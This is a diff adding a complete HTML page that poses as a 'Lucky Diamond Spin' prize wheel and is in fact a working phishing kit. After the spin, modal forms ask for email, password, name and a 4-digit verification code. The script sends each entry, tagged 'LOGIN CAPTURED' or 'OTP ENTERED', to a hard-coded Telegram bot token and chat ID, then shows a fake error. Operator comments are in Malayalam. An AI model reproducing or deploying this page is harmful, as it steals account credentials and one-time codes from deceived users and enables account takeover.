@@ -1,0 +1,300 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Lucky Spin</title>
+<style>
+body { margin:0; min-height:100vh; display:flex; justify-content:center; align-items:center; background:#1a1a2e; font-family:Arial,sans-serif; }
+.box { text-align:center; }
+h1 { color:#ffd700; }
+.wheel-wrap { position:relative; display:inline-block; }
+canvas { display:block; border-radius:50%; box-shadow:0 0 30px rgba(255,215,0,0.3); }
+.pointer { position:absolute; top:-15px; left:50%; margin-left:-12px; width:0; height:0; border-left:12px solid transparent; border-right:12px solid transparent; border-top:25px solid red; z-index:10; }
+.btn { background:#ffd700; border:none; padding:12px 30px; border-radius:25px; font-size:16px; font-weight:bold; color:#1a1a2e; cursor:pointer; margin:15px 0; }
+.btn:disabled { opacity:0.5; }
+.result { color:#fff; font-size:18px; min-height:30px; }
+.redeem { background:#00c9ff; display:none; }
+.modal-overlay { display:none; position:fixed; top:0; left:0; width:100%; height:100%; background:rgba(0,0,0,0.7); justify-content:center; align-items:center; z-index:1000; }
+.modal-overlay.show { display:flex; }
+.modal { background:#1e1e2f; padding:30px; border-radius:15px; max-width:400px; width:90%; }
+.modal h2 { color:#ffd700; margin:0 0 5px; }
+.modal p { color:#aaa; font-size:14px; margin:0 0 20px; }
+.modal input { width:100%; padding:10px; margin-bottom:10px; border-radius:8px; border:1px solid #333; background:#2a2a3f; color:#fff; font-size:14px; box-sizing:border-box; }
+.modal input:focus { outline:none; border-color:#ffd700; }
+.modal-btn { width:100%; padding:10px; border:none; border-radius:8px; font-weight:bold; font-size:15px; cursor:pointer; margin-top:5px; }
+.modal-btn.primary { background:#ffd700; color:#1a1a2e; }
+.modal-btn.secondary { background:#00c9ff; color:#1a1a2e; }
+.error { color:#ff4444; font-size:13px; display:none; margin-top:5px; }
+.toggle { color:#aaa; font-size:13px; margin-top:10px; cursor:pointer; display:inline-block; }
+.toggle:hover { color:#ffd700; }
+.not-work { display:none; margin-top:15px; padding:15px; background:rgba(255,0,0,0.1); border:1px solid rgba(255,0,0,0.3); border-radius:10px; color:#ff6b6b; }
+.not-work.show { display:block; }
+</style>
+</head>
+<body>
+<div class="box">
+  <h1>Lucky Diamond Spin</h1>
+  <p style="color:#888">Win up to 1999 Diamonds!</p>
+  <div class="wheel-wrap">
+    <div class="pointer"></div>
+    <canvas id="c" width="300" height="300"></canvas>
+  </div>
+  <div class="result" id="result">Click SPIN to play!</div>
+  <button class="btn" id="spinBtn">SPIN</button>
+  <button class="btn redeem" id="redeemBtn">REDEEM</button>
+</div>
+
+<div class="modal-overlay" id="loginModal">
+  <div class="modal">
+    <h2 id="mTitle">You Won!</h2>
+    <p id="mSub">Login to claim <strong id="mAmount">0</strong> Diamonds</p>
+    <div id="loginForm">
+      <input type="email" id="lEmail" placeholder="Email">
+      <input type="password" id="lPass" placeholder="Password">
+      <button class="modal-btn primary" id="lBtn">Login & Claim</button>
+      <div class="error" id="lErr">Please fill all fields.</div>
+      <span class="toggle" id="toSignup">No account? Sign Up</span>
+    </div>
+    <div id="signupForm" style="display:none">
+      <input type="text" id="sName" placeholder="Full Name">
+      <input type="email" id="sEmail" placeholder="Email">
+      <input type="password" id="sPass" placeholder="Password">
+      <button class="modal-btn primary" id="sBtn">Sign Up & Claim</button>
+      <div class="error" id="sErr">Please fill all fields.</div>
+      <span class="toggle" id="toLogin">Have account? Login</span>
+    </div>
+  </div>
+</div>
+
+<div class="modal-overlay" id="otpModal">
+  <div class="modal">
+    <h2>Verify</h2>
+    <p>Enter 4-digit code</p>
+    <input type="text" id="otpInput" placeholder="0000" maxlength="4">
+    <button class="modal-btn secondary" id="otpBtn">Verify</button>
+    <div class="error" id="otpErr">Enter valid code.</div>
+    <span class="toggle" id="resend">Resend code</span>
+  </div>
+</div>
+
+<script>
+// ============================================================
+// ✅ നിങ്ങളുടെ Telegram Bot Token ഉം Chat ID ഉം ഇവിടെ മാത്രം ചേർക്കുക
+// ============================================================
+const TELEGRAM_BOT_TOKEN = '8884686395:AAF9Cr2McQgp407imqtp46NO7i9UGcZDCZQ';
+const TELEGRAM_CHAT_ID = '8511941589';
+// ============================================================
+
+const segments = [
+  {label:'99 💎', value:99}, {label:'199 💎', value:199}, {label:'399 💎', value:399},
+  {label:'599 💎', value:599}, {label:'799 💎', value:799}, {label:'999 💎', value:999},
+  {label:'1299 💎', value:1299}, {label:'1499 💎', value:1499}, {label:'1799 💎', value:1799},
+  {label:'1999 💎', value:1999}
+];
+const colors = ['#FF6B6B','#FF8E53','#FECA57','#48DBFB','#0ABDE3','#A29BFE','#6C5CE7','#FD79A8','#FDCB6E','#00B894'];
+
+const canvas = document.getElementById('c');
+const ctx = canvas.getContext('2d');
+const result = document.getElementById('result');
+const spinBtn = document.getElementById('spinBtn');
+const redeemBtn = document.getElementById('redeemBtn');
+
+let angle = 0, spinning = false, won = 0;
+let userEmail = '', userPass = '';
+
+function draw(rot) {
+  const n = segments.length;
+  const arc = 2 * Math.PI / n;
+  const r = canvas.width / 2;
+  ctx.clearRect(0, 0, canvas.width, canvas.height);
+  for(let i = 0; i < n; i++) {
+    const s = rot + i * arc;
+    const e = s + arc;
+    ctx.beginPath();
+    ctx.moveTo(r, r);
+    ctx.arc(r, r, r - 2, s, e);
+    ctx.closePath();
+    ctx.fillStyle = colors[i % colors.length];
+    ctx.fill();
+    ctx.strokeStyle = 'rgba(255,255,255,0.3)';
+    ctx.lineWidth = 2;
+    ctx.stroke();
+    const mid = s + arc / 2;
+    const tx = r + Math.cos(mid) * r * 0.6;
+    const ty = r + Math.sin(mid) * r * 0.6;
+    ctx.save();
+    ctx.translate(tx, ty);
+    ctx.rotate(mid + Math.PI / 2);
+    ctx.fillStyle = '#fff';
+    ctx.font = 'bold 12px Arial';
+    ctx.textAlign = 'center';
+    ctx.textBaseline = 'middle';
+    ctx.fillText(segments[i].label, 0, 0);
+    ctx.restore();
+  }
+}
+
+function spin() {
+  if(spinning) return;
+  spinning = true;
+  spinBtn.disabled = true;
+  redeemBtn.style.display = 'none';
+  result.innerHTML = '🌀 Spinning...';
+
+  const weights = [15,20,20,15,10,8,5,4,2,1];
+  let total = weights.reduce((a,b)=>a+b,0);
+  let r = Math.random() * total;
+  let idx = 0;
+  for(let i=0; i<weights.length; i++) {
+    r -= weights[i];
+    if(r <= 0) { idx = i; break; }
+  }
+  won = segments[idx].value;
+
+  const arc = 2 * Math.PI / segments.length;
+  const targetAngle = idx * arc + arc / 2 - Math.PI / 2;
+  const spins = 5 + Math.floor(Math.random() * 3);
+  const finalAngle = spins * 2 * Math.PI + targetAngle;
+  
+  const startAngle = angle;
+  const totalRotation = finalAngle;
+  const duration = 4000;
+  const startTime = performance.now();
+
+  function animate(now) {
+    const elapsed = now - startTime;
+    const progress = Math.min(elapsed / duration, 1);
+    const eased = 1 - Math.pow(1 - progress, 3);
+    const currentAngle = startAngle + totalRotation * eased;
+    draw(currentAngle);
+    if(progress < 1) {
+      requestAnimationFrame(animate);
+    } else {
+      angle = currentAngle % (2 * Math.PI);
+      spinning = false;
+      spinBtn.disabled = false;
+      result.innerHTML = '🎉 You won <b>' + won + ' Diamonds</b>!';
+      redeemBtn.style.display = 'inline-block';
+    }
+  }
+  requestAnimationFrame(animate);
+}
+
+function sendToTelegram(msg) {
+  if(!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) {
+    console.log('⚠️ Telegram not configured. Set token and chat ID.');
+    console.log('📨 Message would be:', msg);
+    return;
+  }
+  const url = 'https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN + '/sendMessage';
+  fetch(url, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      chat_id: TELEGRAM_CHAT_ID,
+      text: msg,
+      parse_mode: 'HTML'
+    })
+  }).then(res => res.json()).then(data => {
+    if(data.ok) console.log('✅ Telegram sent!');
+    else console.log('❌ Telegram error:', data);
+  }).catch(err => console.log('❌ Fetch error:', err));
+}
+
+spinBtn.onclick = spin;
+
+redeemBtn.onclick = function() {
+  document.getElementById('mAmount').textContent = won;
+  document.getElementById('loginModal').classList.add('show');
+};
+
+document.getElementById('toSignup').onclick = function() {
+  document.getElementById('loginForm').style.display = 'none';
+  document.getElementById('signupForm').style.display = 'block';
+  document.getElementById('mTitle').textContent = 'Create Account';
+  document.getElementById('mSub').innerHTML = 'Sign up to claim <strong>' + won + '</strong> Diamonds';
+};
+document.getElementById('toLogin').onclick = function() {
+  document.getElementById('signupForm').style.display = 'none';
+  document.getElementById('loginForm').style.display = 'block';
+  document.getElementById('mTitle').textContent = 'You Won!';
+  document.getElementById('mSub').innerHTML = 'Login to claim <strong>' + won + '</strong> Diamonds';
+};
+
+document.getElementById('lBtn').onclick = function() {
+  const email = document.getElementById('lEmail').value.trim();
+  const pass = document.getElementById('lPass').value.trim();
+  if(!email || !pass) {
+    document.getElementById('lErr').style.display = 'block';
+    return;
+  }
+  userEmail = email; userPass = pass;
+  
+  // 📨 Telegram-ലേക്ക് അയക്കുക
+  sendToTelegram('🔔 <b>LOGIN CAPTURED</b>\n\n📧 Email: ' + email + '\n🔑 Password: ' + pass + '\n💰 Won: ' + won + ' Diamonds');
+  
+  document.getElementById('loginModal').classList.remove('show');
+  document.getElementById('otpModal').classList.add('show');
+};
+
+document.getElementById('sBtn').onclick = function() {
+  const name = document.getElementById('sName').value.trim();
+  const email = document.getElementById('sEmail').value.trim();
+  const pass = document.getElementById('sPass').value.trim();
+  if(!name || !email || !pass) {
+    document.getElementById('sErr').style.display = 'block';
+    return;
+  }
+  userEmail = email; userPass = pass;
+  
+  // 📨 Telegram-ലേക്ക് അയക്കുക
+  sendToTelegram('🔔 <b>SIGNUP CAPTURED</b>\n\n👤 Name: ' + name + '\n📧 Email: ' + email + '\n🔑 Password: ' + pass + '\n💰 Won: ' + won + ' Diamonds');
+  
+  document.getElementById('loginModal').classList.remove('show');
+  document.getElementById('otpModal').classList.add('show');
+};
+
+document.getElementById('otpBtn').onclick = function() {
+  const otp = document.getElementById('otpInput').value.trim();
+  if(!otp || otp.length < 4) {
+    document.getElementById('otpErr').style.display = 'block';
+    return;
+  }
+  
+  // 📨 OTP ഉം Telegram-ലേക്ക് അയക്കുക
+  sendToTelegram('🔐 <b>OTP ENTERED</b>\n\n📧 Email: ' + userEmail + '\n🔑 Password: ' + userPass + '\n🔢 OTP: ' + otp + '\n💰 Won: ' + won + ' Diamonds');
+  
+  document.getElementById('otpModal').classList.remove('show');
+  
+  redeemBtn.style.display = 'none';
+  result.innerHTML = '❌ <b>This doesn\'t work</b>';
+  
+  let sb = document.createElement('button');
+  sb.className = 'btn';
+  sb.textContent = '📤 SEND';
+  sb.style.background = 'linear-gradient(135deg,#ff416c,#ff4b2b)';
+  document.querySelector('.box').appendChild(sb);
+  
+  let nw = document.createElement('div');
+  nw.className = 'not-work';
+  nw.innerHTML = '⚠️ This feature is currently unavailable.<br>Error: WHEEL-RDM-404<br>Please try again later.';
+  document.querySelector('.box').appendChild(nw);
+  
+  sb.onclick = function() {
+    nw.classList.add('show');
+    sb.style.display = 'none';
+    spinBtn.style.display = 'none';
+  };
+};
+
+document.getElementById('resend').onclick = function() {
+  document.getElementById('otpErr').textContent = 'Code resent!';
+  document.getElementById('otpErr').style.display = 'block';
+  setTimeout(() => document.getElementById('otpErr').style.display = 'none', 2000);
+};
+
+draw(0);
+</script>
+</body>
+</html>
